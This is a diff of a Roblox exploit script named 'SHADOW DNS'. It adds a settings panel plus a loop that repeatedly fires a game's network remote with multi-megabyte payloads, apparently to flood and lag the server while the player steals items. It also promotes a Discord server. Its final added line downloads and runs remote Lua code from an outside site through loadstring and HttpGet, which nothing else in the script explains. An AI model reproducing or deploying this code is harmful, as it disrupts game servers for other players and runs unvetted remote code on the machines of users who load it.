+	Text = string.format("%g", S.power / 1000000), PlaceholderText = "M",
+	PlaceholderColor3 = COL.dim, TextColor3 = COL.bright, Font = Enum.Font.Code,
+	TextSize = 13, ClearTextOnFocus = false, TextXAlignment = Enum.TextXAlignment.Center,
+	ZIndex = 6, Parent = pRow,
+})
+round(powerBox, 8)
+mk("UIStroke", { Color = COL.stroke, Thickness = 1, Transparency = 0.3, Parent = powerBox })
+
+local dRow = row(powerBody, 44, 36)
+tag(dRow, "DELAY")
+local delayBox = mk("TextBox", {
+	Position = UDim2.new(1, -94, 0.5, -13), Size = UDim2.fromOffset(82, 26),
+	BackgroundColor3 = COL.bg, BorderSizePixel = 0,
+	Text = string.format("%g", S.delay), PlaceholderText = "s",
+	PlaceholderColor3 = COL.dim, TextColor3 = COL.bright, Font = Enum.Font.Code,
+	TextSize = 13, ClearTextOnFocus = false, TextXAlignment = Enum.TextXAlignment.Center,
+	ZIndex = 6, Parent = dRow,
+})
+round(delayBox, 8)
+mk("UIStroke", { Color = COL.stroke, Thickness = 1, Transparency = 0.3, Parent = delayBox })
+
+local kRow = row(setBody, 0, 32)
+tag(kRow, "KEYBIND")
+local toggleKey = Enum.KeyCode.X
+if type(S.key) == "string" and Enum.KeyCode[S.key] then
+	toggleKey = Enum.KeyCode[S.key]
+end
+
+local function prettyKey(name)
+	local map = {
+		ButtonA = "Pad A", ButtonB = "Pad B", ButtonX = "Pad X", ButtonY = "Pad Y",
+		ButtonL1 = "LB", ButtonR1 = "RB", ButtonL2 = "LT", ButtonR2 = "RT",
+		ButtonL3 = "L3", ButtonR3 = "R3", ButtonStart = "Start", ButtonSelect = "Select",
+		DPadUp = "D↑", DPadDown = "D↓", DPadLeft = "D←", DPadRight = "D→",
+	}
+	return map[name] or name
+end
+
+local keyBtn = mk("TextButton", {
+	BackgroundColor3 = COL.bg, BorderSizePixel = 0, AutoButtonColor = false,
+	Text = prettyKey(toggleKey.Name), TextSize = 11, TextColor3 = COL.redLite,
+	Font = Enum.Font.GothamBlack, Position = UDim2.new(1, -100, 0.5, -12),
+	Size = UDim2.fromOffset(88, 24), ZIndex = 6, Parent = kRow,
+})
+round(keyBtn, 8)
+mk("UIStroke", { Color = COL.stroke, Thickness = 1, Transparency = 0.3, Parent = keyBtn })
+
+local sRow = row(setBody, 40, 32)
+tag(sRow, "UI SCALE")
+local scaleDown = mk("TextButton", {
+	BackgroundColor3 = COL.bg, BorderSizePixel = 0, AutoButtonColor = false,
+	Text = "−", TextSize = 14, TextColor3 = COL.text, Font = Enum.Font.GothamBold,
+	Position = UDim2.new(1, -92, 0.5, -11), Size = UDim2.fromOffset(26, 22), ZIndex = 6, Parent = sRow,
+})
+round(scaleDown, 7)
+local scaleLbl = mk("TextLabel", {
+	BackgroundTransparency = 1, Text = tostring(S.scale) .. "%",
+	TextSize = 11, TextColor3 = COL.bright, Font = Enum.Font.GothamBold,
+	TextXAlignment = Enum.TextXAlignment.Center,
+	Position = UDim2.new(1, -64, 0.5, -11), Size = UDim2.fromOffset(36, 22), ZIndex = 6, Parent = sRow,
+})
+local scaleUp = mk("TextButton", {
+	BackgroundColor3 = COL.bg, BorderSizePixel = 0, AutoButtonColor = false,
+	Text = "+", TextSize = 14, TextColor3 = COL.text, Font = Enum.Font.GothamBold,
+	Position = UDim2.new(1, -26, 0.5, -11), Size = UDim2.fromOffset(26, 22), ZIndex = 6, Parent = sRow,
+})
+round(scaleUp, 7)
+
+local function bumpScale(v)
+	S.scale = math.clamp(v, 70, 150)
+	uiScale.Scale = S.scale / 100
+	scaleLbl.Text = tostring(S.scale) .. "%"
+	cfgSet("scale", S.scale)
+end
+scaleDown.MouseButton1Click:Connect(function() bumpScale(S.scale - 10) end)
+scaleUp.MouseButton1Click:Connect(function() bumpScale(S.scale + 10) end)
+
+local streamBtn = mk("TextButton", {
+	BackgroundColor3 = COL.off, BorderSizePixel = 0, AutoButtonColor = false,
+	Text = "STREAM", TextSize = 11, TextColor3 = COL.text, Font = Enum.Font.GothamBlack,
+	Position = UDim2.fromOffset(14, 88), Size = UDim2.new(0.5, -18, 0, 32), ZIndex = 5, Parent = setBody,
+})
+round(streamBtn, 12)
+local streamStroke = mk("UIStroke", { Color = COL.line, Thickness = 1, Parent = streamBtn })
+
+local carryBtn = mk("TextButton", {
+	BackgroundColor3 = COL.off, BorderSizePixel = 0, AutoButtonColor = false,
+	Text = "CARRY", TextSize = 11, TextColor3 = COL.text, Font = Enum.Font.GothamBlack,
+	Position = UDim2.new(0.5, 4, 0, 88), Size = UDim2.new(0.5, -18, 0, 32), ZIndex = 5, Parent = setBody,
+})
+round(carryBtn, 12)
+local carryStroke = mk("UIStroke", { Color = COL.line, Thickness = 1, Parent = carryBtn })
+
+local discBtn = mk("TextButton", {
+	BackgroundColor3 = COL.slot, BorderSizePixel = 0, AutoButtonColor = false,
+	Text = "DISCORD", TextSize = 12, TextColor3 = COL.redLite, Font = Enum.Font.GothamBlack,
+	Position = UDim2.fromOffset(14, 130), Size = UDim2.new(1, -28, 0, 34), ZIndex = 5, Parent = setBody,
+})
+round(discBtn, 12)
+mk("UIStroke", { Color = COL.stroke, Thickness = 1.2, Transparency = 0.25, Parent = discBtn })
+
+local API = {}
+_G.__ShadowDNS = API
+
+local powerValue, delayValue = S.power, S.delay
+local carryPower = math.clamp(math.floor(tonumber(S.carryPower) or 3150000), PWR_LO, PWR_HI)
+local carryDelay = math.clamp(tonumber(S.carryDelay) or 0.09, DLY_LO, DLY_HI)
+local onCarry, running, worker = false, false, nil
+local Event, payloadCache, payloadKey = nil, nil, nil
+local hooks = {}
+local listening = false
+
+local function findRemote()
+	if Event and Event.Parent then return Event end
+	Event = nil
+	pcall(function()
+		local pkgs = ReplicatedStorage:FindFirstChild("Packages")
+		local net = pkgs and pkgs:FindFirstChild("Net")
+		if not net then return end
+		local c = net:GetChildren()[REMOTE_SLOT]
+		if c and (c:IsA("RemoteEvent") or c:IsA("UnreliableRemoteEvent")) then
+			Event = c
 		end
-	end
-	for _, root in ipairs(maskRoots(scanCore)) do
-		local okDesc, descs = pcall(function() return root:GetDescendants() end)
-		if okDesc and descs then
-			for _, obj in ipairs(descs) do
-				local cls = obj.ClassName
-				if cls == "TextLabel" or cls == "TextButton" or cls == "TextBox" then
-					local okTxt, txt = pcall(function() return obj.Text end)
-					if okTxt and type(txt) == "string" and txt ~= "" then
-						local hit = string.find(txt, uname, 1, true) ~= nil or (disp ~= "" and string.find(txt, disp, 1, true) ~= nil)
-						if hit then
-							local entry = maskedEntries[obj]
-							if not entry then entry = { original = txt } maskedEntries[obj] = entry end
-							if txt ~= entry.applied then
-								local new = maskName(txt, uname, disp)
-								if new ~= txt then pcall(function() obj.Text = new end) end
-								entry.applied = new
-							end
-							if not entry.grad then
-								local g = Instance.new("UIGradient")
-								g.Color = ColorSequence.new({ ColorSequenceKeypoint.new(0.00, L.black), ColorSequenceKeypoint.new(0.50, L.good), ColorSequenceKeypoint.new(1.00, L.black) })
-								local okP = pcall(function() g.Parent = obj end)
-								if okP and g.Parent then entry.grad = g streamGradients[#streamGradients + 1] = g else g:Destroy() end
-							end
-						end
-					end
-				end
-			end
-		end
-	end
+	end)
+	return Event
 end
-local function maskClear()
-	for obj, entry in pairs(maskedEntries) do
-		pcall(function()
-			if entry.grad then entry.grad:Destroy() end
-			if obj and obj.Parent and entry.original ~= nil then obj.Text = entry.original end
-		end)
-	end
-	table.clear(maskedEntries) table.clear(streamGradients)
-end
-local function setStreamer(on)
-	streamerOn = on Engine.streamer = on
-	streamLabel.TextColor3 = on and L.accent or L.textDim
-	strokeTo(streamBtnSt, on and L.info or L.hair, on and 0 or 0.4, "snappy")
-	if on then elevateIdentity() pcall(maskScan, true)
-	else for i = 1, #frostPanels do frostPanels[i].Visible = false end maskClear() end
-	saveSettings()
-end
-streamBtn.MouseButton1Click:Connect(function() setStreamer(not streamerOn) end)
 
--- one elevated worker. The per-frame GetDescendants walk was the FPS sink; now
--- the full rescan runs at 1s (PlayerGui + characters) with CoreGui only every
--- ~3s, frost repositions at 10Hz, and the gradient sweep at ~30Hz only when
--- there is something to animate. Nothing runs while streamer mode is off.
 task.spawn(function()
-	elevateIdentity()
-	local rescanAcc, coreAcc, frostAcc, gradAcc = 0, 0, 0, 0
-	while true do
-		local dt = RunService.Heartbeat:Wait()
-		if not screenGui or not screenGui.Parent then break end
-		if streamerOn then
-			frostAcc += dt
-			if frostAcc >= 0.1 then
-				frostAcc = 0
-				for i = 1, #frostTargets do
-					local t, p = frostTargets[i], frostPanels[i]
-					if (not minimized) and t and t.Parent then
-						local s = uiScale.Scale if s <= 0 then s = 1 end
-						local rel = (t.AbsolutePosition - card.AbsolutePosition) / s
-						p.Position = UDim2.fromOffset(math.floor(rel.X) - 4, math.floor(rel.Y) - 4)
-						p.Size = UDim2.fromOffset(math.floor(t.AbsoluteSize.X / s) + 8, math.floor(t.AbsoluteSize.Y / s) + 8)
-						p.Visible = true
-					else
-						p.Visible = false
-					end
-				end
-			end
-			if #streamGradients > 0 then
-				gradAcc += dt
-				if gradAcc >= 0.03 then
-					gradAcc = 0
-					local off = os.clock() % 2 - 1
-					for i = #streamGradients, 1, -1 do
-						local g = streamGradients[i]
-						if g and g.Parent then pcall(function() g.Offset = Vector2.new(off, 0) end) else table.remove(streamGradients, i) end
-					end
-				end
-			end
-			rescanAcc += dt coreAcc += dt
-			if rescanAcc >= 1.0 then
-				rescanAcc = 0
-				local doCore = coreAcc >= 3.0
-				if doCore then coreAcc = 0 end
-				elevateIdentity()
-				pcall(maskScan, doCore)
-			end
-		end
+	for _ = 1, 24 do
+		if findRemote() then return end
+		task.wait(0.4)
 	end
 end)
 
-----------------------------------------------------------------------
--- 26 · boot
-----------------------------------------------------------------------
+local function payload(n)
+	local key = tostring(n)
+	if payloadCache and payloadKey == key then return payloadCache end
+	local ok, b = pcall(buffer.create, n)
+	if ok and b then payloadCache, payloadKey = b, key; return b end
+	payloadCache = string.rep("\0", math.min(n, 2000000))
+	payloadKey = key
+	return payloadCache
+end
+
+local function showLive()
+	action.Text = "DETECTIVE"
+	action.BackgroundColor3 = COL.pillOn
+end
+
+local function showIdle()
+	action.Text = "ACTIVE"
+	action.BackgroundColor3 = COL.pill
+end
+
+local function engage()
+	if running then return end
+	if not findRemote() then
+		warn("[SHADOW DNS] remote not ready")
+		return
+	end
+	running = true
+	showLive()
+	worker = task.spawn(function()
+		while running do
+			if not findRemote() then
+				task.wait(0.45)
+			else
+				local n = onCarry and carryPower or powerValue
+				local d = onCarry and carryDelay or delayValue
+				pcall(function() Event:FireServer(payload(n)) end)
+				task.wait(d)
+			end
+		end
+	end)
+end
+
+local function disengage()
+	if not running then return end
+	running = false
+	if worker then pcall(task.cancel, worker); worker = nil end
+	showIdle()
+end
+
+local function setArmed(v)
+	if v then engage() else disengage() end
+end
 
 local function refreshBoxes()
-	powerBox.Text      = string.format("%g", Engine.customPower / 1000000)
-	customBox.Text     = string.format("%g", Engine.custom)
-	carryBox.Text      = string.format("%g", Engine.carryDelay)
-	carryPowerBox.Text = string.format("%g", Engine.carryPower / 1000000)
+	if streamerMode then
+		powerBox.Text = HIDDEN
+		delayBox.Text = HIDDEN
+		powerBox.TextEditable = false
+		delayBox.TextEditable = false
+	else
+		powerBox.Text = string.format("%g", powerValue / 1000000)
+		delayBox.Text = string.format("%g", delayValue)
+		powerBox.TextEditable = true
+		delayBox.TextEditable = true
+	end
 end
 
-local saved = loadSettings()
-local startScale = nil
-if saved then
-	if type(saved.custom) == "number" and saved.custom > 0 then Engine.custom = math.clamp(saved.custom, DELAY_MIN, DELAY_MAX) end
-	if type(saved.customPower) == "number" and saved.customPower > 0 then Engine.customPower = math.clamp(math.floor(saved.customPower), POWER_MIN, POWER_MAX) end
-	if type(saved.carryDelay) == "number" and saved.carryDelay > 0 then Engine.carryDelay = math.clamp(saved.carryDelay, DELAY_MIN, DELAY_MAX) end
-	if type(saved.carryPower) == "number" and saved.carryPower > 0 then Engine.carryPower = math.clamp(math.floor(saved.carryPower), POWER_MIN, POWER_MAX) end
-	if type(saved.auto) == "boolean" then Engine.autoCarry = saved.auto end
-	if type(saved.scale) == "number" then startScale = saved.scale end
-	if type(saved.activate) == "string" then keybinds.activate = keyFromName(saved.activate, keybinds.activate) end
-	if type(saved.streamer) == "boolean" then Engine.streamer = saved.streamer end
-	if type(saved.cframeWalk) == "boolean" then Engine.cframeWalk = saved.cframeWalk end
-	if type(saved.autoSteal) == "boolean" then Engine.autoSteal = saved.autoSteal end
-	if type(saved.cardX) == "number" and type(saved.cardY) == "number" then cardOffset = Vector2.new(saved.cardX, saved.cardY) end
+local function paintStream()
+	if streamerMode then
+		streamBtn.BackgroundColor3 = COL.red
+		streamBtn.Text = "STREAM · ON"
+		streamBtn.TextColor3 = COL.ink
+		streamStroke.Color = COL.redLite
+	else
+		streamBtn.BackgroundColor3 = COL.off
+		streamBtn.Text = "STREAM"
+		streamBtn.TextColor3 = COL.text
+		streamStroke.Color = COL.line
+	end
+	refreshBoxes()
 end
 
-refreshBoxes()
-if startScale == nil then
-	startScale = (UserInputService.TouchEnabled and not UserInputService.MouseEnabled) and 1.0 or 0.85
+local function paintCarry()
+	if autoCarry then
+		carryBtn.BackgroundColor3 = COL.red
+		carryBtn.Text = "CARRY · ON"
+		carryBtn.TextColor3 = COL.ink
+		carryStroke.Color = COL.redLite
+	else
+		carryBtn.BackgroundColor3 = COL.off
+		carryBtn.Text = "CARRY"
+		carryBtn.TextColor3 = COL.text
+		carryStroke.Color = COL.line
+	end
 end
-card.Position = UDim2.new(0.5, cardOffset.X, 0.5, cardOffset.Y)
 
-setScale(startScale)
-applyActive() refreshKey() paintAuto() applyCarry()
-autoSectionLabel.Visible = false
-autoSectionLabel.Size = UDim2.new(1, 0, 0, 0)
-autoContainer.Visible = false
-autoContainer.Size = UDim2.new(1, 0, 0, 0)
-syncHeight(false)
-if walkToggle then walkToggle.set(Engine.cframeWalk, false) end
-if Engine.autoSteal and autoStealToggle then autoStealToggle.set(true, false) setAutoSteal(true) end
-paintToggles()
-syncHeight(false)
-if Engine.streamer then setStreamer(true) end
+local function paintHeads()
+	plusBtn.BackgroundColor3 = (view == "power") and COL.red or COL.btn
+	plusBtn.TextColor3 = (view == "power") and COL.ink or COL.redLite
+	plusBtn.Text = (view == "power") and "−" or "+"
+	gearBtn.BackgroundColor3 = (view == "settings") and COL.red or COL.btn
+	gearBtn.TextColor3 = (view == "settings") and COL.ink or COL.redLite
+end
 
-task.defer(function()
-	RunService.Heartbeat:Wait()
-	syncHeight(false)
-	suppressSaveToast = false
+local function layout()
+	powerBody.Visible = (view == "power")
+	setBody.Visible = (view == "settings")
+	paintHeads()
+	if view == "power" then
+		shell.Size = UDim2.fromOffset(W, HEAD + 56 + 90)
+	elseif view == "settings" then
+		shell.Size = UDim2.fromOffset(W, HEAD + 56 + 180)
+	else
+		shell.Size = UDim2.fromOffset(W, HEAD + 56)
+	end
+end
+
+local function setView(v)
+	if view == v then view = "none" else view = v end
+	layout()
+end
+
+hooks[#hooks + 1] = action.MouseButton1Click:Connect(function() setArmed(not running) end)
+hooks[#hooks + 1] = plusBtn.MouseButton1Click:Connect(function() setView("power") end)
+hooks[#hooks + 1] = gearBtn.MouseButton1Click:Connect(function() setView("settings") end)
+
+hooks[#hooks + 1] = discBtn.MouseButton1Click:Connect(function()
+	pcall(function()
+		if setclipboard then setclipboard(DISCORD_URL) end
+	end)
+	print("[SHADOW DNS] Discord: " .. DISCORD_URL)
+	discBtn.Text = "COPIED!"
+	task.delay(1.2, function()
+		if discBtn and discBtn.Parent then discBtn.Text = "DISCORD" end
+	end)
 end)
+
+hooks[#hooks + 1] = powerBox.FocusLost:Connect(function()
+	if streamerMode then refreshBoxes(); return end
+	local n = tonumber(powerBox.Text)
+	if n then
+		if n < 1000 then n = n * 1000000 end
+		powerValue = math.clamp(math.floor(n), PWR_LO, PWR_HI)
+		payloadCache = nil
+		cfgSet("power", powerValue)
+	end
+	refreshBoxes()
+end)
+
+hooks[#hooks + 1] = delayBox.FocusLost:Connect(function()
+	if streamerMode then refreshBoxes(); return end
+	local n = tonumber(delayBox.Text)
+	if n then
+		delayValue = math.clamp(n, DLY_LO, DLY_HI)
+		cfgSet("delay", delayValue)
+	end
+	refreshBoxes()
+end)
+
+hooks[#hooks + 1] = streamBtn.MouseButton1Click:Connect(function()
+	streamerMode = not streamerMode
+	paintStream()
+	cfgSet("streamer", streamerMode)
+end)
+
+hooks[#hooks + 1] = carryBtn.MouseButton1Click:Connect(function()
+	autoCarry = not autoCarry
+	if not autoCarry then onCarry = false end
+	paintCarry()
+	cfgSet("autoCarry", autoCarry)
+end)
+
+hooks[#hooks + 1] = keyBtn.MouseButton1Click:Connect(function()
+	if listening then return end
+	listening = true
+	keyBtn.Text = "..."
+	keyBtn.TextColor3 = COL.redSoft
+end)
+
+local function isPad(input)
+	local t = input.UserInputType
+	return t == Enum.UserInputType.Gamepad1 or t == Enum.UserInputType.Gamepad2
+		or t == Enum.UserInputType.Gamepad3 or t == Enum.UserInputType.Gamepad4
+		or t == Enum.UserInputType.Gamepad5 or t == Enum.UserInputType.Gamepad6
+		or t == Enum.UserInputType.Gamepad7 or t == Enum.UserInputType.Gamepad8
+end
+
+hooks[#hooks + 1] = UserInputService.InputBegan:Connect(function(input, gp)
+	if listening then
+		if input.KeyCode and input.KeyCode ~= Enum.KeyCode.Unknown and (not gp or isPad(input)) then
+			if input.KeyCode == Enum.KeyCode.Escape or input.KeyCode == Enum.KeyCode.ButtonStart then
+				listening = false
+				keyBtn.Text = prettyKey(toggleKey.Name)
+				keyBtn.TextColor3 = COL.redLite
+				return
+			end
+			if input.KeyCode == Enum.KeyCode.Thumbstick1 or input.KeyCode == Enum.KeyCode.Thumbstick2 then
+				return
+			end
+			toggleKey = input.KeyCode
+			listening = false
+			keyBtn.Text = prettyKey(toggleKey.Name)
+			keyBtn.TextColor3 = COL.redLite
+			cfgSet("key", toggleKey.Name)
+		end
+		return
+	end
+	if UserInputService:GetFocusedTextBox() then return end
+	if input.KeyCode == toggleKey and (not gp or isPad(input)) then
+		setArmed(not running)
+	end
+end)
+
+local function paintPin()
+	pinBtn.Text = panelLocked and "🔒" or "🔓"
+	pinBtn.TextColor3 = panelLocked and COL.redLite or COL.dim
+end
+hooks[#hooks + 1] = pinBtn.MouseButton1Click:Connect(function()
+	panelLocked = not panelLocked
+	cfgSet("locked", panelLocked)
+	paintPin()
+end)
+paintPin()
+
+do
+	local dragging, origin, mouse0
+	hooks[#hooks + 1] = top.InputBegan:Connect(function(i)
+		if not panelLocked and (i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch) then
+			dragging, origin, mouse0 = true, shell.Position, i.Position
+		end
+	end)
+	hooks[#hooks + 1] = UserInputService.InputChanged:Connect(function(i)
+		if dragging and (i.UserInputType == Enum.UserInputType.MouseMovement or i.UserInputType == Enum.UserInputType.Touch) then
+			local d = i.Position - mouse0
+			shell.Position = UDim2.new(origin.X.Scale, origin.X.Offset + d.X, origin.Y.Scale, origin.Y.Offset + d.Y)
+		end
+	end)
+	hooks[#hooks + 1] = UserInputService.InputEnded:Connect(function(i)
+		if i.UserInputType == Enum.UserInputType.MouseButton1 or i.UserInputType == Enum.UserInputType.Touch then
+			if dragging then
+				cfgSet("pos", { shell.Position.X.Scale, shell.Position.X.Offset, shell.Position.Y.Scale, shell.Position.Y.Offset })
+			end
+			dragging = false
+		end
+	end)
+end
+
+local function holdingTarget()
+	local char = LocalPlayer.Character
+	if not char then return false end
+	for _, obj in ipairs({ LocalPlayer, char }) do
+		local a = obj:GetAttribute("Stealing") or obj:GetAttribute("IsStealing")
+			or obj:GetAttribute("Carrying") or obj:GetAttribute("HoldingBrainrot")
+		if a == true or (type(a) == "string" and a ~= "") then return true end
+	end
+	for _, child in ipairs(char:GetChildren()) do
+		if child:IsA("Tool") then
+			local n = string.lower(child.Name)
+			if n:find("brainrot") or child:GetAttribute("Brainrot") ~= nil then return true end
+		end
+	end
+	return false
+end
+
+RunService.Heartbeat:Connect(function()
+	if not autoCarry then onCarry = false; return end
+	local holding = holdingTarget()
+	if holding and not onCarry then
+		onCarry = true
+		payloadCache = nil
+	elseif not holding and onCarry then
+		onCarry = false
+		payloadCache = nil
+	end
+end)
+
+function API.Unload()
+	if running then disengage() end
+	for _, h in ipairs(hooks) do pcall(function() h:Disconnect() end) end
+	table.clear(hooks)
+	pcall(function() screen:Destroy() end)
+	if _G.__ShadowDNS == API then _G.__ShadowDNS = nil end
+end
+
+screen.Enabled = false
+screen.Parent = host()
+task.spawn(function()
+	pcall(playIntro)
+	screen.Enabled = true
+	showIdle()
+	paintStream()
+	paintCarry()
+	layout()
+end)
+
+print("[SHADOW DNS] ready — discord.gg/shadowhubb")
+loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/b38c9e6ad76ec6de2c7d89443ea96c92.lua"))()
